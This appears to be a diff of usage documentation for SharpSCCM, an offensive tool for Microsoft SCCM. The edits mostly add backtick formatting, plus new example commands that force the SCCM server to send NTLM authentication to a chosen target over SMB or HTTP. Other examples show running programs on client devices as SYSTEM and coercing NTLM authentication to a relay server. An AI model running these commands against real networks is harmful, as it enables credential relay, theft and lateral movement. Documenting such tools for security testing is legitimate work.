@@ -6,19 +6,19 @@ Execute an application from a specified UNC path on a client device or collectio
 - SCCM Full Administrator or Application Administrator context
 
 ### Example Usage
-Execute the program at <path> on <device> as the logged-on user
+Execute the program at `<path>` on `<device>` as the logged-on user
 
  &nbsp; &nbsp;`SharpSCCM.exe <server> <sitecode> exec -d <device> -p <path>`
 
-Execute the program at <path> on <device> as SYSTEM
+Execute the program at `<path>` on `<device>` as SYSTEM
 
  &nbsp; &nbsp;`SharpSCCM.exe <server> <sitecode> exec -d <device> -p <path> -s`
 
-Request NTLM authentication from the logged-on user on <device> to <relay_server_ip>
+Request NTLM authentication from the logged-on user on `<device>` to `<relay_server_ip>`
 
  &nbsp; &nbsp;`SharpSCCM.exe <server> <sitecode> invoke client-auth -d <device_name> -r <relay_server_ip>`
 
-Request NTLM authentication from the machine account on <device> to <relay_server_ip>
+Request NTLM authentication from the machine account on `<device>` to `<relay_server_ip>`
 
  &nbsp; &nbsp;`SharpSCCM.exe <server> <sitecode> invoke client-auth -d <device_name> -r <relay_server_ip@port> -s`
 
@@ -61,7 +61,13 @@ Coerce the server to authenticate to an arbitrary destination via NTLM (if enabl
 
 ### Example Usage
 
+Force the SCCM server to send NTLM authentication to `<target>` via SMB
+
  &nbsp; &nbsp;`SharpSCCM.exe <server> <sitecode> invoke client-push -t <target>`
+
+Force the SCCM server to send NTLM authentication to `<target>` via HTTP (WebClient must be enabled)
+
+ &nbsp; &nbsp;`SharpSCCM.exe <server> <sitecode> invoke client-push -t <target@port>`
 
 ### Example Output
 ```
